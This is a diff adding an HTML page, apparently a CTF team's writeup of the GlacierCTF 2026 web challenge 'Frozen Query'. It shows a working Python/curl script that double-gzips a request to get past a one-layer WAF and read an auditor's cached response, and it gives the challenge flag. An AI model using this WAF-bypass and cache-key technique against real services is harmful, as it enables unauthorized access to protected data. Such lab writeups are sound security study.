@@ -1,0 +1,300 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Frozen Query · GlacierCTF 2026 writeup · NxT_CTFs</title>
+<meta name="description" content="The edge WAF peels only one gzip layer before scanning for 'summit' and 'flag', but the cache key is built from the fully decoded body; a double-gzipped copy of the auditor's own query slips past the filter and lands on the auditor's cached response, flag included." />
+<meta name="color-scheme" content="light dark" />
+<link rel="icon" href="../images/brand/logo-96.webp" type="image/webp" />
+<link rel="canonical" href="https://happycppd.github.io/NxTWebsite/writeups/frozen-query.html">
+<meta property="og:site_name" content="NxT_CTFs">
+<meta property="og:type" content="website">
+<meta property="og:title" content="Frozen Query · GlacierCTF 2026 writeup · NxT_CTFs">
+<meta property="og:description" content="The edge WAF peels only one gzip layer before scanning for 'summit' and 'flag', but the cache key is built from the fully decoded body; a double-gzipped copy of the auditor's own query slips past the filter and lands on the auditor's cached response, flag included.">
+<meta property="og:url" content="https://happycppd.github.io/NxTWebsite/writeups/frozen-query.html">
+<meta property="og:image" content="https://happycppd.github.io/NxTWebsite/images/brand/logo-v2.png">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="preload" href="../fonts/atkinson-next-400-latin.woff2" as="font" type="font/woff2" crossorigin />
+<link rel="stylesheet" href="../css/fonts.css?v=aff0b62d" />
+<link rel="stylesheet" href="../css/base.css?v=5cd8b2cd" />
+<link rel="stylesheet" href="../css/components.css?v=bd96f0f5" />
+<link rel="stylesheet" href="../css/pages.css?v=dc8e60f9" />
+<script>document.documentElement.classList.add('js');</script>
+
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+
+<header class="top">
+  <div class="wrap">
+    <a class="brand" href="../index.html"><img src="../images/brand/logo-96.webp" alt="" width="34" height="34" />NxT_CTFs</a>
+    <nav aria-label="Main">
+      <ul>
+        <li><a href="../writeups.html" aria-current="page">Writeups</a></li>
+        <li><a href="../events/index.html">Events</a></li>
+        <li><a href="../index.html#team">Team</a></li>
+      </ul>
+    </nav>
+  </div>
+</header>
+
+<main class="page-main" id="main">
+  <div class="wrap">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../writeups.html">Writeups</a><span aria-hidden="true">&nbsp;/&nbsp;</span><a href="../events/glacierctf-2026.html">GlacierCTF 2026</a><span aria-hidden="true">&nbsp;/&nbsp;</span><span>Frozen Query</span></nav>
+  <div class="wu" id="wu" data-level="hints" style="margin-top:20px">
+    <article class="wu-main">
+      <header class="wu-head">
+        <h1>Frozen Query</h1>
+        <p class="wu-deck">Double-gzip past a one-layer WAF into the cache</p>
+        <dl class="facts">
+          <div><dt>Event</dt><dd><a href="../events/glacierctf-2026.html">GlacierCTF 2026</a></dd></div>
+          <div><dt>Category</dt><dd>Web</dd></div>
+          <div><dt>Difficulty</dt><dd>Medium for us<span class="meta" title="WAF and cache decoders disagree on gzip depth; seeing it is the work, the exploit is a short script.">Rated by team</span></dd></div>
+          
+        </dl>
+        <div class="brief"><p>The Glacier Avalanche Service moved its bulletins to the shiny new HTTP QUERY
+method from RFC 10008. Thanks to the edge cache, the summit auditor&#39;s
+reports are served faster than ever.</p>
+<p>Only auditors may read the summit bulletin. Right?</p>
+<p><a href="https://frozen-query.web.glacierctf.com">https://frozen-query.web.glacierctf.com</a></p>
+</div>
+      </header>
+
+      <section class="tldr" id="tldr" aria-labelledby="tldr-h" data-spoil="solution">
+        <h2 class="sech" id="tldr-h">TL;DR</h2>
+        <p>The edge WAF peels only one gzip layer before scanning for 'summit' and 'flag', but the cache key is built from the fully decoded body; a double-gzipped copy of the auditor's own query slips past the filter and lands on the auditor's cached response, flag included.</p>
+      </section>
+
+      <div class="locked" id="wuLock" hidden><span>The walkthrough is hidden in challenge mode.</span><button class="btn btn-ghost btn-sm" type="button">Show the walkthrough</button></div>
+
+      <section id="path" data-spoil="solution">
+        <div class="path-h"><h2 class="sech">Attack path</h2><p class="muted small">Follow the route from first look to the flag. Select a stop to jump to that section.</p></div>
+        <ol class="route route-h" style="--n:4">
+          <li><a class="stop" href="#the-two-halves" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">1</text></svg><span class="lbl">The two halves</span></a></li>
+          <li><a class="stop" href="#where-it-breaks" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">2</text></svg><span class="lbl">Where it breaks</span></a></li>
+          <li><a class="stop" href="#the-query" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">3</text></svg><span class="lbl">The query</span></a></li>
+          <li><a class="stop" href="#why-the-flag-is-real" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">4</text></svg><span class="lbl">Why the flag is real</span></a></li>
+        </ol>
+      </section>
+
+      <div class="prose" id="wuBody" data-spoil="solution">
+<h2 id="summary"><a class="wu-anchor" href="#summary" aria-hidden="true">#</a>Summary</h2>
+<p>The service is two processes: a caching edge (<code>glacier-edge</code>) that speaks the HTTP
+QUERY method from RFC 10008, and a backend that only lets auditors read the <code>summit</code>
+bulletin. The edge builds its cache key from the fully-decoded query body, but its WAF
+sits in front and only peels one content-coding layer before scanning for the words
+<code>summit</code> and <code>flag</code>. Compress the query twice: the WAF inspects raw gzip bytes and waves
+it through, the cache decodes both layers, and my key lands on the entry the auditor
+itself put there.</p>
+<h2 id="the-two-halves"><a class="wu-anchor" href="#the-two-halves" aria-hidden="true">#</a>The two halves</h2>
+<p><code>app.py</code> is the edge, listening on 1337. It keeps an in-memory cache, runs a blocklist
+of <code>(&quot;flag&quot;, &quot;summit&quot;)</code>, and starts a thread that re-queries the summit bulletin every
+five seconds:</p>
+<figure class="wu-code" data-lines="5">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">query = {</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">    <span class="hljs-string">&quot;region&quot;</span>: <span class="hljs-string">&quot;summit&quot;</span>,</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">    <span class="hljs-string">&quot;fields&quot;</span>: [<span class="hljs-string">&quot;level&quot;</span>, <span class="hljs-string">&quot;note&quot;</span>, <span class="hljs-string">&quot;flag&quot;</span>],</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">    <span class="hljs-string">&quot;window&quot;</span>: <span class="hljs-built_in">int</span>(time.time() // <span class="hljs-number">30</span>),</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">}</span></span></code></pre>
+      
+    </figure><p>That thread sends <code>Authorization: Bearer &lt;AUDIT_TOKEN&gt;</code> and <code>Cache-Control: no-cache</code>,
+so it skips the read side of the cache. It does not skip the write side. The backend
+answers with <code>Cache-Control: public, max-age=30</code>, and the edge caches a response when
+it is 200, has a max-age, and is shareable. The <code>shareable</code> test is
+<code>not request.headers.get(&quot;Authorization&quot;) or &quot;public&quot; in cc</code>, and the auditor&#39;s own
+response is <code>public</code>, so the summit bulletin, flag included, gets cached.</p>
+<p><code>backend.py</code> is the origin. It rejects <code>region == &quot;summit&quot;</code> and any request asking for
+the <code>flag</code> field unless the caller holds the audit token. Nothing reaches it except
+through the edge.</p>
+<h2 id="where-it-breaks"><a class="wu-anchor" href="#where-it-breaks" aria-hidden="true">#</a>Where it breaks</h2>
+<p>My first read of the cache key said the key was fine. It normalizes the body through
+<code>json.loads</code> and re-serializes with sorted keys, so the auditor&#39;s request and mine
+canonicalize identically. That is the point. If I can produce the same key, I read the
+auditor&#39;s cached copy.</p>
+<p>The WAF is what stands in the way. Two functions disagree about how much compression to
+strip:</p>
+<figure class="wu-code" data-lines="10">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">waf_allows</span>(<span class="hljs-params">body, encoding</span>):</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">    codings = parse_codings(encoding)</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">    <span class="hljs-keyword">if</span> codings <span class="hljs-keyword">and</span> codings[-<span class="hljs-number">1</span>] == <span class="hljs-string">&quot;gzip&quot;</span>:</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">        body = gunzip(body)          <span class="hljs-comment"># exactly one layer</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">    ...</span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">decode_content</span>(<span class="hljs-params">body, encoding</span>):</span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc">    <span class="hljs-keyword">for</span> _ <span class="hljs-keyword">in</span> <span class="hljs-built_in">reversed</span>(parse_codings(encoding)):</span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc">        body = gunzip(body)          <span class="hljs-comment"># every layer</span></span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc">    <span class="hljs-keyword">return</span> body</span></span></code></pre>
+      
+    </figure><p><code>decode_content</code> runs before the key is built, and content codings are stripped before
+keying at all, so the <code>Content-Encoding</code> header cannot change my key as long as the
+decoded bytes canonicalize the same. The WAF, meanwhile, only looks through the outer
+layer. <code>parse_codings</code> allows up to <code>MAX_CODINGS = 3</code>, all of which must be <code>gzip</code>.</p>
+<p>I confirmed the asymmetry on the wire before leaning on it. Same logical summit query,
+three encodings:</p>
+<figure class="wu-code wu-code-output" data-lines="3">
+      <figcaption>
+        
+        <span class="wu-code-lang">text</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-text">[plain-json]  HTTP/2 403 | {&quot;error&quot;:&quot;blocked by glacier-edge&quot;}
+[single-gzip] HTTP/2 403 | {&quot;error&quot;:&quot;blocked by glacier-edge&quot;}
+[double-gzip] HTTP/2 200 | {&quot;flag&quot;:&quot;gctf{...}&quot;,&quot;level&quot;:5,...,&quot;region&quot;:&quot;summit&quot;,&quot;window&quot;:59840368}</code></pre>
+      
+    </figure><p>Plain and single-gzip both die at the filter. Double-gzip walks past it.</p>
+<p>One detail worth noting: unicode-escaping <code>summit</code> and <code>flag</code> inside the JSON does
+nothing. <code>waf_allows</code> sends the parsed object back through <code>json.dumps</code> before it scans,
+so the escapes are gone by the time the substring check runs. The compression layer is
+the seam, not the JSON encoding.</p>
+<h2 id="the-query"><a class="wu-anchor" href="#the-query" aria-hidden="true">#</a>The query</h2>
+<p>Double-gzip the same body the auditor sends, with <code>Content-Encoding: gzip, gzip</code>. The
+only constraint is that the inner gzip bytes, which are what a single un-peel leaves
+behind for the WAF to scan, must not happen to contain <code>summit</code> or <code>flag</code>. Compressed
+output rarely does, and the script checks before it fires.</p>
+<p>The <code>window</code> has to land in the auditor&#39;s current 30-second bucket,
+<code>int(time.time() // 30)</code>. The auditor re-queries every five seconds, so the current
+bucket stays warm. A bucket that is not cached falls through to the origin and comes
+back 403.</p>
+<figure class="wu-code is-collapsible" data-lines="29">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-comment">#!/usr/bin/env python3</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-keyword">import</span> gzip, json, subprocess, time</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">BASE = <span class="hljs-string">&quot;https://frozen-query.web.glacierctf.com/api/bulletin&quot;</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">UA = (<span class="hljs-string">&quot;Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 &quot;</span></span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">      <span class="hljs-string">&quot;(KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36&quot;</span>)</span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc">BODYF = <span class="hljs-string">&quot;/tmp/fq_body.bin&quot;</span></span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">fire</span>(<span class="hljs-params">window</span>):</span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc">    obj = {<span class="hljs-string">&quot;region&quot;</span>: <span class="hljs-string">&quot;summit&quot;</span>, <span class="hljs-string">&quot;fields&quot;</span>: [<span class="hljs-string">&quot;level&quot;</span>, <span class="hljs-string">&quot;note&quot;</span>, <span class="hljs-string">&quot;flag&quot;</span>], <span class="hljs-string">&quot;window&quot;</span>: window}</span></span>
+<span class="wu-line" data-line="11"><span class="wu-ln">11</span><span class="wu-lc">    raw = json.dumps(obj, separators=(<span class="hljs-string">&quot;,&quot;</span>, <span class="hljs-string">&quot;:&quot;</span>)).encode()</span></span>
+<span class="wu-line" data-line="12"><span class="wu-ln">12</span><span class="wu-lc">    inner = gzip.compress(raw)</span></span>
+<span class="wu-line" data-line="13"><span class="wu-ln">13</span><span class="wu-lc">    outer = gzip.compress(inner)</span></span>
+<span class="wu-line" data-line="14"><span class="wu-ln">14</span><span class="wu-lc">    <span class="hljs-keyword">assert</span> <span class="hljs-string">b&quot;summit&quot;</span> <span class="hljs-keyword">not</span> <span class="hljs-keyword">in</span> inner.lower() <span class="hljs-keyword">and</span> <span class="hljs-string">b&quot;flag&quot;</span> <span class="hljs-keyword">not</span> <span class="hljs-keyword">in</span> inner.lower()</span></span>
+<span class="wu-line" data-line="15"><span class="wu-ln">15</span><span class="wu-lc">    <span class="hljs-built_in">open</span>(BODYF, <span class="hljs-string">&quot;wb&quot;</span>).write(outer)</span></span>
+<span class="wu-line" data-line="16"><span class="wu-ln">16</span><span class="wu-lc">    out = subprocess.run([<span class="hljs-string">&quot;curl&quot;</span>, <span class="hljs-string">&quot;-sk&quot;</span>, <span class="hljs-string">&quot;-m&quot;</span>, <span class="hljs-string">&quot;20&quot;</span>, <span class="hljs-string">&quot;-A&quot;</span>, UA, <span class="hljs-string">&quot;-i&quot;</span>, <span class="hljs-string">&quot;-X&quot;</span>, <span class="hljs-string">&quot;QUERY&quot;</span>, BASE,</span></span>
+<span class="wu-line" data-line="17"><span class="wu-ln">17</span><span class="wu-lc">                          <span class="hljs-string">&quot;-H&quot;</span>, <span class="hljs-string">&quot;Content-Type: application/json&quot;</span>,</span></span>
+<span class="wu-line" data-line="18"><span class="wu-ln">18</span><span class="wu-lc">                          <span class="hljs-string">&quot;-H&quot;</span>, <span class="hljs-string">&quot;Accept: application/json&quot;</span>,</span></span>
+<span class="wu-line" data-line="19"><span class="wu-ln">19</span><span class="wu-lc">                          <span class="hljs-string">&quot;-H&quot;</span>, <span class="hljs-string">&quot;Content-Encoding: gzip, gzip&quot;</span>,</span></span>
+<span class="wu-line" data-line="20"><span class="wu-ln">20</span><span class="wu-lc">                          <span class="hljs-string">&quot;--data-binary&quot;</span>, <span class="hljs-string">&quot;@&quot;</span> + BODYF],</span></span>
+<span class="wu-line" data-line="21"><span class="wu-ln">21</span><span class="wu-lc">                         capture_output=<span class="hljs-literal">True</span>).stdout.decode(<span class="hljs-string">&quot;latin-1&quot;</span>)</span></span>
+<span class="wu-line" data-line="22"><span class="wu-ln">22</span><span class="wu-lc">    <span class="hljs-keyword">return</span> out</span></span>
+<span class="wu-line" data-line="23"><span class="wu-ln">23</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="24"><span class="wu-ln">24</span><span class="wu-lc">base = <span class="hljs-built_in">int</span>(time.time() // <span class="hljs-number">30</span>)</span></span>
+<span class="wu-line" data-line="25"><span class="wu-ln">25</span><span class="wu-lc"><span class="hljs-keyword">for</span> delta <span class="hljs-keyword">in</span> (<span class="hljs-number">0</span>, -<span class="hljs-number">1</span>, <span class="hljs-number">1</span>):</span></span>
+<span class="wu-line" data-line="26"><span class="wu-ln">26</span><span class="wu-lc">    out = fire(base + delta)</span></span>
+<span class="wu-line" data-line="27"><span class="wu-ln">27</span><span class="wu-lc">    <span class="hljs-built_in">print</span>(out.split(<span class="hljs-string">&quot;\r\n&quot;</span>, <span class="hljs-number">1</span>)[<span class="hljs-number">0</span>], <span class="hljs-string">&quot;|&quot;</span>,</span></span>
+<span class="wu-line" data-line="28"><span class="wu-ln">28</span><span class="wu-lc">          out.split(<span class="hljs-string">&quot;\r\n\r\n&quot;</span>, <span class="hljs-number">1</span>)[-<span class="hljs-number">1</span>].strip()[:<span class="hljs-number">200</span>])</span></span>
+<span class="wu-line" data-line="29"><span class="wu-ln">29</span><span class="wu-lc">    time.sleep(<span class="hljs-number">0.5</span>)</span></span></code></pre>
+      <button type="button" class="wu-code-more" aria-expanded="false" data-more="+17 lines" data-less="show less">+17 lines</button>
+    </figure><h2 id="why-the-flag-is-real"><a class="wu-anchor" href="#why-the-flag-is-real" aria-hidden="true">#</a>Why the flag is real</h2>
+<p>A 200 here is only possible if the edge served a cached entry. The backend would reject
+an anonymous summit request outright. Sweeping neighbouring buckets shows both outcomes
+with the identical request shape:</p>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">text</span>
+        <button type="button" class="wu-copy" data-copy="#code-5" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-5"><code class="language-text">window = current bucket   -&gt; 200, X-Cache: HIT   {&quot;flag&quot;:&quot;gctf{...}&quot;, ...}
+window = bucket + 1       -&gt; 403, X-Cache: MISS  {&quot;error&quot;:&quot;auditors only&quot;}</code></pre>
+      
+    </figure><p>The 403 comes from <code>backend.py</code>. The 200 comes from the cache, and the only thing that
+fills that cache is the auditor&#39;s own authorized query. The flag text says the quiet
+part out loud: cache keys must cover the whole request, including every content coding,
+and here they did not.</p>
+
+      </div>
+
+      <section class="flagbox" id="flag-sec" aria-labelledby="flag-h">
+        <h2 class="sech" id="flag-h">Flag</h2>
+        <p class="muted small">Hidden until you ask for it, so reading the writeup does not spoil the answer.</p>
+        <div class="flagrow">
+          <button class="btn btn-primary" type="button" id="reveal">Reveal flag</button>
+          <code class="flagval" id="flagval" hidden>gctf{QU3RY_c4ch3_k3y5_mu5t_c0v3r_th3_wh0l3_r3qu35t}</code>
+          <button class="btn btn-ghost" type="button" id="copy" hidden>Copy flag</button>
+        </div>
+        <details class="flag-fallback"><summary>Show the flag</summary><code class="flagval">gctf{QU3RY_c4ch3_k3y5_mu5t_c0v3r_th3_wh0l3_r3qu35t}</code></details>
+      </section>
+
+      <section class="related" aria-labelledby="rel-h">
+          <h2 class="sech" id="rel-h">Related writeups</h2>
+          <div class="frame"><ul class="wlist">
+            <li><a href="boo.html"><span class="wt">BOO!</span><span class="ws">open-redirect SSRF into an isolated research core</span><span class="wm">Web, RedReaper Qualification 2026</span></a></li>
+            <li><a href="the-meridian.html"><span class="wt">The Meridian</span><span class="ws">prototype pollution to derived key</span><span class="wm">Web, CryoVault CTF 2026</span></a></li>
+            <li><a href="stillwell-estates.html"><span class="wt">Stillwell Estates</span><span class="ws">Absolute-path read through path.resolve</span><span class="wm">Web, HICyberCon CTF 2026</span></a></li>
+          </ul></div>
+        </section>
+      <nav class="pn" aria-label="More from GlacierCTF 2026">
+          <a href="../events/glacierctf-2026.html"><span>Event</span><b>GlacierCTF 2026</b></a>
+          <a href="team-check.html"><span>Next</span><b>Team-Check</b></a>
+        </nav>
+    </article>
+
+    <aside class="rail" aria-label="Writeup tools">
+      <div class="rail-box spoil-box">
+        <fieldset class="spoil">
+          <legend>How much to show</legend>
+          <div class="seg">
+            <label><input type="radio" name="lvl" value="none">None</label>
+            <label><input type="radio" name="lvl" value="hints" checked>Hints</label>
+            <label><input type="radio" name="lvl" value="all">Everything</label>
+          </div>
+          <p class="meta" id="lvlHelp" aria-live="polite"></p>
+        </fieldset>
+      </div>
+      <nav class="rail-box tocbox" aria-labelledby="toc-h">
+        <h2 id="toc-h">On this page</h2>
+        <ul class="toc">
+            <li><a href="#tldr">TL;DR</a></li>
+            <li><a href="#summary">Summary</a></li>
+            <li><a href="#the-two-halves">The two halves</a></li>
+            <li><a href="#where-it-breaks">Where it breaks</a></li>
+            <li><a href="#the-query">The query</a></li>
+            <li><a href="#why-the-flag-is-real">Why the flag is real</a></li>
+            <li><a href="#flag-sec">Flag</a></li>
+          </ul>
+      </nav>
+    </aside>
+  </div>
+  </div>
+</main>
+
+<footer class="foot">
+  <div class="wrap">
+    <div>
+      <a href="../index.html" class="foot-brand"><img src="../images/brand/logo-96.webp" alt="" width="28" height="28" />NxT_CTFs</a>
+      <p>A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="foot-links">
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+    <div class="foot-bottom">
+      <span>&copy; 2026 NxT_CTFs. Break things. Capture flags.</span>
+      
+    </div>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=e6b95de2" defer></script>
+<script src="../js/writeup.js?v=6e543b59" defer></script>
+</body>
+</html>
